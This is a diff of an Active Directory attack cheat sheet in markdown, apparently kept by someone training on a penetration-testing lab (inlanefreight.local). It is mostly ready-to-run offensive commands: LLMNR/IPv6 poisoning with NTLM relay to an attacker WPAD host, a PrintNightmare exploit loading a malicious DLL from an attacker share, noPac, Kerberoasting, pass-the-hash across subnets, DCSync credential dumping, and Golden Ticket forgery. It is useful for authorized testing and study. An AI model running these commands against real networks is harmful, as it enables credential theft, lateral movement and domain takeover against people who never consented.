@@ -1,20 +1,46 @@
- Active Directory Enumeration & Attacks
+# 🏰 ACTIVE DIRECTORY — ATTACK FLOW
 
-> [!ABSTRACT] Goal
-> Enumerate the AD environment, identify misconfigurations and privilege escalation paths, harvest credentials, and ultimately compromise the domain (Domain Admin / Enterprise Admin).
+> [!TLDR] Goal
+> **Any domain user → Domain Admin → Enterprise Admin.** Map with BloodHound, harvest creds, walk the shortest path, dominate, then clean up so you don't break the DC.
+>
+> 🗂️ Section cockpit → [[🗂️ AD_HUB]]  ·  ⚡ Vars first → [[⚡ 0_AD_QUICKSTART]]  ·  📜 Checklist → [[📜 AD-Checklist]]
 
-> [!CAUTION] Rule
-> **⚠️ Map the full AD environment with BloodHound BEFORE launching attacks.** Blind attacks waste time, trigger alerts, and can lock out accounts. Always check the password policy before spraying.
-
----
-
-## 📋 Overview
-
-Active Directory penetration testing follows a distinct lifecycle: **Enumeration** (mapping users, groups, and trusts), **Credential Harvesting** (Roasting, Spraying, Relaying), **Lateral Movement** (moving between hosts using stolen hashes/tickets), and **Domain Dominance** (DCSync, Golden Tickets, Trust Abuse). 
+> [!CAUTION] The two rules that save your run
+> 1. 🩸 **BloodHound BEFORE attacks.** Blind swings waste time, trip alerts, and lock accounts. → [[🩸 12_BloodHound]]
+> 2. 🔒 **Check lockout policy BEFORE spraying.** `net accounts /domain`. Threshold 3 + 5 sprays = whole domain locked = failed objective.
 
 ---
 
-## 🔍 Phase 1: AD Enumeration & Mapping
+## 🚀 FIRST MOVES (fresh domain foothold)
+
+> [!example] In order, every time
+> 1. 🔧 Set target / DC / domain / creds → [[⚡ 0_AD_QUICKSTART]]
+> 2. ✅ Validate: `nxc smb DC -u user -p pass` → watch for `[+]` / `(Pwn3d!)`
+> 3. 🩸 Collect BloodHound **now** (Phase 1) → mark owned → "Shortest Path to Domain Admins"
+> 4. 🍖 Bank the freebies: Kerberoast + AS-REP (Phase 2) — seconds of work
+> 5. 🗺️ Let the graph pick your Phase 4 edge; walk it.
+
+---
+
+## 🧭 WHERE AM I? → JUMP
+
+> [!question]- Domain situation → destination (expand)
+>
+> | Situation | Go to |
+> | :--- | :--- |
+> | No creds at all | LLMNR poison (Phase 2) · spray guessables |
+> | Username list, no password | AS-REP roast + spray (Phase 2) |
+> | Any valid creds | BloodHound + Kerberoast (Phase 1–2) |
+> | BloodHound shows an ACL edge | Phase 4 → [[📜 13_ACL_Abuse]] |
+> | Delegation flagged | Phase 4 → [[🤝 14_Delegation]] |
+> | ADCS / CA present | Phase 2 → [[📜 15_ADCS]] |
+> | I have replication rights | Phase 4 → DCSync → [[🏰 12_NTDS]] |
+> | I'm DA, need the forest | Phase 5 → [[🌲 _Xross_Forest_Abuse]] |
+> | I'm DA, need to persist | Phase 4/6 → [[🪙 Golden-Ticket]] · [[🔏 Persistence]] |
+
+---
+
+## 🔍 Phase 1: Enumeration & Mapping
 
 ### Initial Domain Enumeration
 ```powershell
@@ -73,6 +99,8 @@ python3 windapsearch.py --dc-ip 172.16.5.5 -d inlanefreight.local -u forend -p K
 python3 windapsearch.py --dc-ip 172.16.5.5 -d inlanefreight.local -u forend -p Klmcargo2 --da
 ```
 
+> [!tip] 🩸 First thing to grep: user **descriptions**. Admins stash plaintext passwords there constantly. Second: `Find-InterestingDomainAcl`. Deep dives → [[👥 02_User_Enumeration]] · [[📖 07_LDAP]] · [[🩸 12_BloodHound]]
+
 ---
 
 ## 💥 Phase 2: Credential Harvesting & Initial Attacks
@@ -97,6 +125,7 @@ ntlmrelayx.py -t ldaps://172.16.5.5 --escalate-user forend            # LDAP Esc
 sudo mitm6 -d inlanefreight.local
 ntlmrelayx.py -6 -t ldaps://172.16.5.5 -wh attacker-wpad.inlanefreight.local --delegate-access
 ```
+→ Deep dive: [[🕸️ 16_LLMNR_NBTNS]]
 
 ### Spraying, AS-REP Roasting & Kerberoasting
 ```bash
@@ -118,6 +147,7 @@ Get-DomainUser -PreauthNotRequired | select samaccountname
 Get-DomainUser -SPN | select samaccountname, serviceprincipalname
 Invoke-Kerberoast -OutputFormat Hashcat | Select-Object -ExpandProperty hash
 ```
+→ Deep dives: [[🍖 10_ASREP_Roasting]] · [[🍖 11_Kerberoasting]] · [[💦 09_Password_Spraying]]
 
 ### Modern AD Exploits & Coercion
 ```bash
@@ -144,6 +174,16 @@ python3 noPac.py inlanefreight.local/forend:Klmcargo2 -dc-ip 172.16.5.5 --impers
 # PrintNightmare (CVE-2021-1675)
 python3 CVE-2021-1675.py inlanefreight.local/forend:Klmcargo2@172.16.5.5 '\\172.16.5.200\share\malicious.dll'
 ```
+→ Deep dive: [[📜 15_ADCS]] · [[🎫  Certipy Quick Ref]] · [[🩸 _Bleeding_Edge_Vuln]]
+
+> [!danger] ⚡ Reflex table — these are the shortcuts that win domains
+> | You have | Do this |
+> | :--- | :--- |
+> | A username list | AS-REP roast first (no creds needed) |
+> | Any creds | Kerberoast + BloodHound immediately |
+> | SMB signing off on hosts | Responder + ntlmrelayx |
+> | A vulnerable cert template | `certipy` ESC1/ESC8 |
+> | Unpatched DC | noPac / Zerologon (⚠️ cleanup required) |
 
 ---
 
@@ -178,10 +218,13 @@ netexec smb 192.168.1.0/24 -u forend -p Klmcargo2 -x "whoami"
 netexec winrm 172.16.5.25 -u forend -p Klmcargo2 -x "whoami"
 netexec mssql 172.16.5.25 -u forend -p Klmcargo2 -q "SELECT @@version"
 ```
+→ Deep dives: [[🧂 13_Pass_The_Hash]] · [[🎟️ 14_Pass_The_Ticket]] · [[🍘 CrackMapExec-Flow]] · [[🗂️ LATERAL_HUB]]
+
+> [!tip] 🧂 Spread before you crack. Got one NTLM hash? PtH it across the whole subnet with `nxc smb <range> -u user -H <hash>` before wasting time on hashcat. A `(Pwn3d!)` anywhere = new foothold.
 
 ---
 
-## 👑 Phase 4: Domain Privilege Escalation & Persistence
+## 👑 Phase 4: Domain PrivEsc & Persistence
 
 ### ACL Abuse & DCSync
 ```powershell
@@ -200,6 +243,7 @@ Add-DomainGroupMember -Identity "Domain Admins" -Members forend
 secretsdump.py inlanefreight.local/forend:Klmcargo2@172.16.5.5
 # mimikatz# lsadump::dcsync /domain:inlanefreight.local /user:krbtgt
 ```
+→ Deep dives: [[📜 13_ACL_Abuse]] · [[🔄 20_DCSync]] · [[🏰 12_NTDS]]
 
 ### Delegation Abuse
 ```powershell
@@ -216,6 +260,7 @@ getST.py -spn cifs/<target-host> -impersonate Administrator inlanefreight.local/
 export KRB5CCNAME=Administrator.ccache
 psexec.py -k -no-pass inlanefreight.local/Administrator@<target-host>
 ```
+→ Deep dive: [[🤝 14_Delegation]]
 
 ### Tickets & Persistence
 ```bash
@@ -233,6 +278,7 @@ ticketer.py -nthash <service-hash> -domain-sid S-1-5-21-3842939050-3880317879-28
 # AdminSDHolder Abuse (Persistent ACL modification)
 # Modify AdminSDHolder container permissions → propagates to protected groups (Domain Admins) hourly via SDProp
 ```
+→ Deep dives: [[🪙 Golden-Ticket]] · [[🥈 Silver Ticket]] · [[🔏 Persistence]]
 
 ---
 
@@ -260,12 +306,12 @@ Get-DomainComputer -Domain <trustedforest.com>
 ```bash
 netexec smb <TRUSTED-DC-IP> -u forend@inlanefreight.local -p Klmcargo2
 ```
+→ Deep dives: [[📖 _Trust_primer]] · [[🌳 19_Trusts]] · [[🌲 _Xross_Forest_Abuse]]
 
 ---
 
 ## 🧠 Phase 6: Post-Exploitation & Cleanup
 
-### Cleanup (Crucial for AD Stability)
 > [!WARNING] Do not break the Domain Controller!
 > - **Zerologon:** You MUST restore the DC machine account password using the `secretsdump.py` output and the `reinstall` script, otherwise the DC will lose its secure channel and break replication.
 > - **Golden Tickets:** To invalidate a Golden Ticket, the `krbtgt` account password must be reset **twice** (due to AD keeping the previous history).
@@ -308,11 +354,8 @@ Active Directory Attack Flow
 
 ---
 
-## 🔗 Related Topics
-- [[🔄 Enum_flow]]
-- [[📜 Windows Privilege Escalation Checklist]]
-- [[🧂 13_Pass_The_Hash]] · [[🎟️ 14_Pass_The_Ticket]]
-- [[🔄 00_PIVOT_WORKFLOW]]
+## 🔗 Related
+🗂️ [[🗂️ AD_HUB]] · [[🔄 Enum_flow]] · [[📜 Windows Privilege Escalation Checklist]] · [[🧂 13_Pass_The_Hash]] · [[🎟️ 14_Pass_The_Ticket]] · [[🔄 00_PIVOT_WORKFLOW]]
 
 ---
 
@@ -321,4 +364,4 @@ Active Directory Attack Flow
 - [ ] Identify a user with `PreauthNotRequired`, perform an AS-REP roast, and crack the hash.
 - [ ] Exploit an ADCS ESC1 vulnerability using `certipy` to request a certificate for the Domain Admin, then authenticate to get the NTLM hash.
 - [ ] Perform a DCSync attack using `secretsdump.py` to extract the `krbtgt` hash, then forge a Golden Ticket using `ticketer.py`.
-- [ ] Abuse a Child-to-Parent domain trust by forging an inter-realm ticket with the Enterprise 
+- [ ] Abuse a Child-to-Parent domain trust by forging an inter-realm ticket with the Enterprise Admins Extra-SID (519).
